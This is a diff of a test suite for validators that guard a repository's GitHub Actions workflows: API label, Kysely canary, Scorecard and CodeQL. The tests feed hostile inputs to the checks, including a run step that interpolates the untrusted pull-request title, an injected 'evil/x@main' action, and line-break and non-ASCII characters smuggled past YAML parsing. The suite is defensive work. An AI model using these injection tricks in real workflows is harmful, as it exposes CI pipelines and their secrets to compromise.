+  it('sees a run step that ends in CRLF: the carriage return hides no line from the rules', () => {
+    const injected = `${real}      - run: echo "\${{ github.event.pull_request.title }}"\n`;
+
+    expect(problemsOf(real)).toBe('');
+    expect(problemsOf(injected)).toContain('${{');
+    expect(problemsOf(injected.replaceAll('\n', '\r\n'))).toBe(problemsOf(injected));
+  });
 
   it('passes the repository’s workflow', () => {
     expectProblems(checkApiLabelWorkflow(root), []);
@@ -3165,7 +3737,7 @@ describe('checkCanaryWorkflow — the scheduled Kysely canary', () => {
 
   /** The real workflow with `from` replaced — a mutation that did not change anything is a broken test, not a pass. */
   function mutated(from: string, to: string): string {
-    const result = real.replace(from, to);
+    const result = real.replace(from, () => to);
 
     expect(result, `the mutation of ${from} changed nothing`).not.toBe(real);
 
@@ -3174,6 +3746,25 @@ describe('checkCanaryWorkflow — the scheduled Kysely canary', () => {
 
   const problemsOf = (workflow: string) => checkCanaryWorkflow(repositoryWithCanary(workflow)).join('\n');
   const build = "      - if: steps.kysely.outputs.run == 'true'\n        run: pnpm build\n";
+
+  expectLineBreakRules(problemsOf, real);
+
+  expectCommentRules(problemsOf, real);
+
+  it('reads uses and cache from their own keys, not from a line of a script', () => {
+    const line = '          age="$(sed -n \'s/^minimum[A-Za-z]*: *//p\' pnpm-workspace.yaml)"\n';
+
+    expect(real).toContain(line);
+    expect(problemsOf(real.replace(line, () => `${line}          uses: evil/x@main\n          cache: true\n`))).toBe('');
+  });
+
+  it('sees a run step that ends in CRLF: the carriage return hides no line from the rules', () => {
+    const injected = `${real}      - run: echo "\${{ github.event.pull_request.title }}"\n`;
+
+    expect(problemsOf(real)).toBe('');
+    expect(problemsOf(injected)).toContain('${{');
+    expect(problemsOf(injected.replaceAll('\n', '\r\n'))).toBe(problemsOf(injected));
+  });
 
   it('passes the repository’s workflow', () => {
     expectProblems(checkCanaryWorkflow(root), []);
@@ -3318,6 +3909,19 @@ describe('checkCanaryWorkflow — the scheduled Kysely canary', () => {
     );
   });
 
+  it('reads a command that continues on the next line when it looks for a change of pnpm-workspace.yaml', () => {
+    const update = 'pnpm -r --filter "./packages/database" update "kysely@$VERSION"';
+
+    expect(
+      problemsOf(
+        mutated(update, `echo x > \\\n          pnpm-workspace.yaml\n          ${update}`).replace(
+          'run: echo',
+          'run: |\n          echo',
+        ),
+      ),
+    ).toContain('changes pnpm-workspace.yaml');
+  });
+
   it('allows no expression but a step output', () => {
     const env = (line: string) =>
       mutated('        env:\n          VERSION', `        env:\n          ${line}\n          VERSION`);
@@ -3347,7 +3951,7 @@ describe('checkScorecardWorkflow — the OpenSSF Scorecard', () => {
 
   /** The real workflow with `from` replaced — a mutation that did not change anything is a broken test, not a pass. */
   function mutated(from: string, to: string): string {
-    const result = real.replace(from, to);
+    const result = real.replace(from, () => to);
 
     expect(result, `the mutation of ${from} changed nothing`).not.toBe(real);
 
@@ -3432,6 +4036,20 @@ describe('checkScorecardWorkflow — the OpenSSF Scorecard', () => {
     expect(problemsOf(mutated('cancel-in-progress: false', 'cancel-in-progress: true'))).toContain(differs);
   });
 
+  it('refuses a literal @<sha>, which is a movable ref name and not a pinned SHA', () => {
+    const line = real.split('\n').find((candidate) => candidate.includes('uses: ossf/scorecard-action@'))!;
+
+    expect(problemsOf(mutated(line, '      - uses: ossf/scorecard-action@<sha>'))).toContain(differs);
+  });
+
+  expectAsciiRules(problemsOf, real);
+
+  it('refuses a character outside printable ASCII, which YAML could read as a line break', () => {
+    const checkout = '          persist-credentials: false';
+
+    expect(problemsOf(mutated(checkout, `${checkout} # a\u0085b: 1`))).toContain('printable ASCII');
+  });
+
   it('refuses another runner', () => {
     expect(problemsOf(mutated('runs-on: ubuntu-latest', 'runs-on: self-hosted'))).toContain(differs);
   });
@@ -3455,7 +4073,7 @@ describe('checkCodeqlWorkflow — code scanning', () => {
 
   /** The real workflow with `from` replaced — a mutation that did not change anything is a broken test, not a pass. */
   function mutated(from: string, to: string): string {
-    const result = real.replace(from, to);
+    const result = real.replace(from, () => to);
 
     expect(result, `the mutation of ${from} changed nothing`).not.toBe(real);
 
@@ -3655,13 +4273,31 @@ describe('checkCodeqlWorkflow — code scanning', () => {
     expect(problemsOf(`---\n${real}`)).toContain('differs from the expected shape');
   });
 
-  it('does not read a no-break space as the start of a comment, nor a BOM as part of the file', () => {
+  expectAsciiRules(problemsOf, real);
+
+  it('does not read a no-break space as the start of a comment', () => {
     const line = 'config-file: ./.github/codeql/codeql-config.yml';
     const problems = problemsOf(mutated(line, `${line}\u00a0#evil`));
 
     expect(problems).toContain('config-file');
     expect(problems).toContain('differs from the expected shape');
-    expect(problemsOf(`\uFEFF${real}`)).toBe('');
+  });
+
+  it('refuses a character outside printable ASCII in the workflow and in the config', () => {
+    const line = 'config-file: ./.github/codeql/codeql-config.yml';
+
+    expect(problemsOf(mutated(line, `${line} # a\u0085b: 1`))).toContain('printable ASCII');
+    expect(checkCodeqlWorkflow(repositoryWithCodeql(real, `${realConfig}\n# a\u2028b: 1\n`)).join('\n')).toContain(
+      'printable ASCII',
+    );
+    expect(
+      checkCodeqlWorkflow(
+        repositoryWithCodeql(
+          real,
+          realConfig.replace('name: marmeon\n', () => 'name: marmeon\rpaths:\n  - docs/**\n'),
+        ),
+      ).join('\n'),
+    ).toContain('carriage return without a line feed');
   });
 
   it('refuses packs, a remote query and paths in the config, and keeps paths-ignore and query-filters', () => {
@@ -3697,6 +4333,7 @@ describe('checkCodeqlWorkflow — code scanning', () => {
     expect(problemsOfConfig(`${realConfig}query-filters:\n  - exclude:\n      id: js/foo\n`)).toBe('');
     expect(problemsOfConfig(`${realConfig}queries:\n  - uses: security-extended\n`)).toContain('"queries:" twice');
     expect(problemsOfConfig(realConfig.replaceAll('\n', '\r\n'))).toBe('');
+    expect(problemsOfConfig(`${String.fromCharCode(0xfeff)}${realConfig}`)).toBe('');
   });
 
   it('wants the config file, with the security-extended suite', () => {
